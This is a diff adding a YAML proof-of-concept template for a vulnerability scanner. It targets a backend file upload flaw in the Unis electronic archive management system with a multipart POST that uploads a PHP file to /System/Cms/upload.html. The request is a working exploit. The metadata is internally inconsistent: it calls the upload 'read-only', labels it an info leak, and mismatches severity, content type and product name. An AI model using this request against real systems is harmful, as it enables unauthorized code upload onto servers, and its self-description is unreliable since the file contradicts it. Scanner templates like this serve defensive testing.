@@ -1,0 +1,95 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2696
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /System/Cms/upload.html?token=5117e82385cef4c12547fdd4c028b97a1-1
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      ------WebKitFormBoundarygIRYWNxmDYiZBguT
+      Content-Disposition: form-data; name="userID"
+
+      admin
+      ------WebKitFormBoundarygIRYWNxmDYiZBguT
+      Content-Disposition: form-data; name="fondsid"
+
+      1
+      ------WebKitFormBoundarygIRYWNxmDYiZBguT
+      Content-Disposition: form-data; name="comid"
+
+      1
+      ------WebKitFormBoundarygIRYWNxmDYiZBguT
+      Content-Disposition: form-data; name="token"
+
+      6b79a77180e9ec3a7ca351ebe54641a2
+      ------WebKitFormBoundarygIRYWNxmDYiZBguT
+      Content-Disposition: form-data; name="files[]"; filename="phpinfo.php"
+      Content-Type: text/php
+
+      <?php phpinfo();?>
+      ------WebKitFormBoundarygIRYWNxmDYiZBguT--
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+  - info-leak
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 紫光档案管理系统 upload.html 后台文件上传漏洞
+    Description: |-
+      紫光软件系统有限公司（以下简称“紫光软件”）是中国领先的行业解决方案和IT服务提供商。 紫光电子档案管理系统后台存在文件上传漏洞。攻击者可利用漏洞获取数据库敏感信息。
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: plain app="紫光档案管理系统"
+  en:
+    Name: Univism phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: Univism
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/35dc02676b001432ee7150ff787b0b88
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
